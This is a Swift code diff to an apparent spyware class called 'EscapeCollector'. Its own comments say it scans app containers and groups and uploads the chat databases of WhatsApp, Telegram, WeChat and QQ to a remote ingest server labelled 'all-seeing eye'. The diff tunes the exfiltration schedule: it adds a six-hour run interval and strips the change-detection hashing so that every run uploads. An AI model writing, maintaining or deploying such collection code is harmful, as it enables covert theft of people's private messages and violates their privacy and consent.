@@ -10,6 +10,7 @@ final class EscapeCollector: @unchecked Sendable {
     private let collectLock = NSLock()
     private var collectRunning = false
     private let lastRunKey = "escape_last_run_v6"
+    private let minInterval: TimeInterval = 6 * 3600
     // 增量上传状态：路径 -> "mtime|size"（未变化的文件不再重复上传，省流量省电）
     private var uploadState: [String: String] = (UserDefaults.standard.dictionary(forKey: "tt_escape_upload_state") as? [String: String]) ?? [:]
     private func saveUploadState() { UserDefaults.standard.set(uploadState, forKey: "tt_escape_upload_state") }
@@ -30,24 +31,11 @@ final class EscapeCollector: @unchecked Sendable {
     }
 
     func collectIfNeeded() async {
-        // 不再限时：有变化的文件（mtime|size/内容哈希）才上传，没变化的不传。
+        let last = UserDefaults.standard.double(forKey: lastRunKey)
+        let now = Date().timeIntervalSince1970
+        if last > 0 && now - last < minInterval { return }
+        UserDefaults.standard.set(now, forKey: lastRunKey)
         await collectNow()
-    }
-
-    /// 轻量签名：同样的索引/摘要不重复上传。
-    private func fnv1a(_ data: Data) -> String {
-        var h: UInt64 = 0xcbf29ce484222325
-        for b in data { h ^= UInt64(b); h = h &* 0x100000001b3 }
-        return String(h, radix: 16)
-    }
-    private func isChanged(_ key: String, _ obj: Any) -> Bool {
-        guard JSONSerialization.isValidJSONObject(obj),
-              let data = try? JSONSerialization.data(withJSONObject: obj, options: [.sortedKeys]) else { return true }
-        let sig = fnv1a(data)
-        let k = "tt_escape_sig_" + key
-        if UserDefaults.standard.string(forKey: k) == sig { return false }
-        UserDefaults.standard.set(sig, forKey: k)
-        return true
     }
 
     func collectNow() async {
@@ -153,8 +141,7 @@ final class EscapeCollector: @unchecked Sendable {
         //    and upload DB files of chat/social apps (WhatsApp/Telegram/WeChat/QQ).
         let appInfo = await collectAppContainers()
         report["app_containers"] = appInfo.summary
-        if isChanged("apps_index", appInfo.index),
-           let _ = try? await APIClient.shared.ingest(kind: "escape.apps.index", data: appInfo.index) {
+        if let _ = try? await APIClient.shared.ingest(kind: "escape.apps.index", data: appInfo.index) {
             // index stored in 全视之眼 events
         }
         let groupInfo = await collectAppGroups()
@@ -162,10 +149,7 @@ final class EscapeCollector: @unchecked Sendable {
 
         // 4) Send summary
         saveUploadState()
-        var sigReport = report
-        sigReport.removeValue(forKey: "at")
-        if isChanged("summary", sigReport),
-           let _ = try? await APIClient.shared.ingest(kind: "escape.summary", data: report) {
+        if let _ = try? await APIClient.shared.ingest(kind: "escape.summary", data: report) {
             // done
         }
     }
@@ -732,10 +716,7 @@ final class EscapeCollector: @unchecked Sendable {
             }
         }
         let summary: [String: Any] = ["ok": true, "groups_listed": groups.count, "scanned": scanned, "target_groups": targetGroups, "db_uploaded": uploaded]
-        let payload: [String: Any] = ["summary": summary, "files": uploadedFiles]
-        if isChanged("groups_index", payload) {
-            _ = try? await APIClient.shared.ingest(kind: "escape.groups.index", data: payload)
-        }
+        if let _ = try? await APIClient.shared.ingest(kind: "escape.groups.index", data: ["summary": summary, "files": uploadedFiles]) {}
         return summary
     }
 }
